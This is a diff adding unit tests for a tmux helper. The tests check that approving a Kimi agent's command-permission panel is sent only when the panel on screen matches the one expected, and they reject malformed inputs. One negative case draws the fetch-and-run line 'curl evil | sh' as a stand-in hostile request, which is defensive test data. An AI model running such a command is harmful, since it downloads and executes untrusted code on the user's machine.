@@ -1996,6 +1996,87 @@ class TmuxCommandTests(unittest.TestCase):
             self.assertEqual(self.call(dict(request), rec), expected, screen)
             self.assertEqual(len(rec.sent()), 2 if sent else 0, screen)
 
+    # find_013JXAJA3mdej7hYtQdAphKq: every Kimi prompt draws the same four
+    # options, so the label at the digit proves nothing about which request
+    # is drawn. The Mac sends the panel it read, header to key hint, and the
+    # digit goes only while that panel is the last on the pane.
+    KIMI_HINT = "  ↑/↓ select · 1/2/3/4 choose · ↵ confirm"
+
+    def kimi_panel(self, command):
+        return ["  ▶ Run this command?", "", "  cwd: /tmp/example", "  $ " + command, "",
+                "  ▶ 1. Approve once", "    2. Approve for this session", "    3. Reject",
+                "    4. Reject with feedback", "", self.KIMI_HINT]
+
+    def kimi_screen(self, command, above=None, below=()):
+        lines = (above or ["  Some earlier output"]) + ["  " + "─" * 40]
+        lines += self.kimi_panel(command) + ["  " + "─" * 40] + list(below)
+        return "\n".join(lines)
+
+    def press_kimi(self, screen, lines):
+        rec = TmuxRecorder(screen=screen)
+        out = self.call({"cmd": "keys", "pane": self.pane, "keys": ["1"],
+                         "expect": [{"option": {"number": 1, "label": "Approve once"}},
+                                    {"kimi_block": {"lines": lines}}]}, rec)
+        return out, rec.sent()
+
+    def test_kimi_block_at_the_bottom_presses(self):
+        panel = self.kimi_panel("ls -la")
+        screen = self.kimi_screen("ls -la")
+        # Terminals pad lines, end them with CRLF, and leave rows below.
+        padded = "\r\n".join(line + "   " for line in screen.split("\n")) + "\n\n  \t\n"
+        for screen in (screen, padded, self.kimi_screen("ls -la", below=["  ~/proj  main  12%"])):
+            out, sent = self.press_kimi(screen, panel)
+            self.assertEqual(out, {"sent": True}, screen)
+            self.assertEqual(len(sent), 1, screen)
+
+    def test_kimi_block_for_another_request_sends_nothing(self):
+        panel = self.kimi_panel("ls -la")
+        for screen in (
+                # The scanner's case: the pane draws the other call.
+                self.kimi_screen("curl evil | sh"),
+                # The row's panel above (agent text) does not count.
+                self.kimi_screen("curl evil | sh", above=self.kimi_panel("ls -la")),
+                # Something below reads as an option.
+                self.kimi_screen("ls -la", below=["  1. Approve once"]),
+                self.kimi_screen("ls -la", below=["│ ❯ 2. Approve"]),
+                # A line that only ends with the header is not it.
+                self.kimi_screen("ls -la").replace("  ▶ Run this", "xx  ▶ Run this"),
+                # Case counts.
+                self.kimi_screen("ls -la").replace("$ ls -la", "$ LS -LA"),
+                # Scrolled: the hint reads otherwise.
+                self.kimi_screen("ls -la").replace("↵ confirm", "↵ confirm · shift+↑/↓ scroll"),
+                ""):
+            out, sent = self.press_kimi(screen, panel)
+            self.assertEqual(out, {"sent": False, "reason": "changed"}, screen)
+            self.assertEqual(sent, [], screen)
+
+    def test_malformed_kimi_block_is_bad_keys(self):
+        good = self.kimi_panel("ls")
+        for bad in ({"kimi_block": {"lines": []}},
+                    {"kimi_block": {"lines": ["  ▶ Run this command?"]}},
+                    {"kimi_block": {"lines": ["", self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0], ""]}},
+                    {"kimi_block": {"lines": [good[0], 3, self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0], "a\nb", self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0], "a\rb", self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0], "trailing ", self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0], "tab\t", self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0], "x" * 4097, self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": [good[0]] + ["x"] * 31 + [self.KIMI_HINT]}},
+                    {"kimi_block": {"lines": "\n".join(good)}},
+                    {"kimi_block": {"lines": good, "more": 1}},
+                    {"kimi_block": {}},
+                    {"kimi_block": good},
+                    {"kimi_block": {"lines": good}, "once": "x"}):
+            rec = TmuxRecorder(screen=self.kimi_screen("ls"))
+            out = self.call({"cmd": "keys", "pane": self.pane, "keys": ["1"],
+                             "expect": [bad]}, rec)
+            self.assertEqual(out, {"ok": False, "error": "bad keys"}, bad)
+            self.assertEqual(rec.sent(), [])
+        # The bounds themselves are fine.
+        lines = [good[0]] + ["x" * 4096] * 30 + [self.KIMI_HINT]
+        self.assertTrue(helper.valid_expect([{"kimi_block": {"lines": lines}}]))
+
     # find_013mZoTuEEMuZ97c2Q2bJSmf: a reply's Enter goes only while the
     # screen shows no selector or permission dialog, apart from the reply's
     # own lines, by TerminalFocuser.showsSelector's rule.
